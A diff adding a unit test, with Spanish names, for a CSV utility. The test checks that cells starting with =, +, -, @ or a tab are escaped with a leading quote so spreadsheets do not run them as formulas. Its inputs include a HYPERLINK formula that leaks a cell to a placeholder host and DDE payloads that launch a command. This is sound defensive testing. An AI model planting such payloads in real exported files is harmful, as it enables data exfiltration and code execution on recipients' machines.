@@ -90,6 +90,20 @@ prueba("CSV: escribir y leer con comas, comillas y saltos", function () {
   igual(U.leerCSV("a;b\n1;2"), [["a", "b"], ["1", "2"]]);
 });
 
+prueba("CSV: una celda que empieza con = + - @ no se ejecuta como fórmula (seguridad, 23 nov)", function () {
+  var U = nuevoContexto().util;
+  function celda(v) { return U.leerCSV(U.escribirCSV([["x"], [v]]))[1][0]; }
+  igual(celda('=HYPERLINK("http://x.example/?"&A1,"clic")'), '\'=HYPERLINK("http://x.example/?"&A1,"clic")');
+  igual(celda("+cmd|' /C calc'!A0"), "'+cmd|' /C calc'!A0");
+  igual(celda("-2+3+cmd|' /C calc'!A0"), "'-2+3+cmd|' /C calc'!A0");
+  igual(celda("@SUM(1+1)*cmd|' /C calc'!A0"), "'@SUM(1+1)*cmd|' /C calc'!A0");
+  igual(celda("\t=1+1"), "'\t=1+1");
+  // lo normal no cambia: números, negativos, teléfonos con +, texto con = en medio
+  igual(celda("-5"), "-5"); igual(celda("-12.50"), "-12.50"); igual(celda("+1 267-304-3650"), "+1 267-304-3650"); igual(celda("(215) 555-0142"), "(215) 555-0142");
+  igual(celda("Pizza = rica"), "Pizza = rica"); igual(celda("Café -Sol"), "Café -Sol"); igual(celda(1234), "1234"); igual(celda(-3), "-3");
+  igual(U.escribirCSV([[null, "a"]]).replace("\ufeff", ""), ",a");
+});
+
 /* ---------------- Cálculo de venta ---------------- */
 prueba("calcularVenta(): subtotal, descuento %, IVA y Soda Tax en centavos", function () {
   var LP = nuevoContexto(), D = LP.datos;
